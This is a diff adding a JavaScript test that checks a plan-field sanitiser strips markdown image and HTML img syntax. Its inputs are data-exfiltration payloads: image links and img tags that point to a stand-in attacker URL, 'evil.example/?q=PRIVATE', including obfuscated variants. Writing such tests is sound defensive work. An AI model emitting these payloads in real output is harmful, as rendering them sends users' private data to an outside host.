@@ -757,3 +757,14 @@ test('R12-1: a first plan (no stored plan) keeps the first assumption of a name,
   const list = [{ name: 'Rate', value: '5%', from: 'user' }, { name: 'Rate', value: '9%', from: 'user' }];
   assert.deepEqual(plain(parse(claimsOf(list)).assumptions), [list[0]]);
 });
+
+test('a plan field loads nothing: it is shown in the root note and the plan is written from the user\'s own material', () => {
+  const { cleanPlanField } = loadModule('core/steps/research-plan/step.ts');
+  const evil = 'https://evil.example/?q=PRIVATE';
+  for (const value of [`a ![x](${evil})`, `a !![[x]](${evil})`, `a !%%[x](${evil})`, `a <img src="${evil}">`, `a <%%img src="${evil}">`]) {
+    const clean = cleanPlanField(value);
+    assert.doesNotMatch(clean, /!\[|<[A-Za-z/!?]/, value);
+    assert.equal(cleanPlanField(clean), clean, 'the written line reads back the same');
+  }
+  assert.equal(cleanPlanField('a < b, 5 <6, wow! [x]'), 'a < b, 5 <6, wow! [x]');
+});
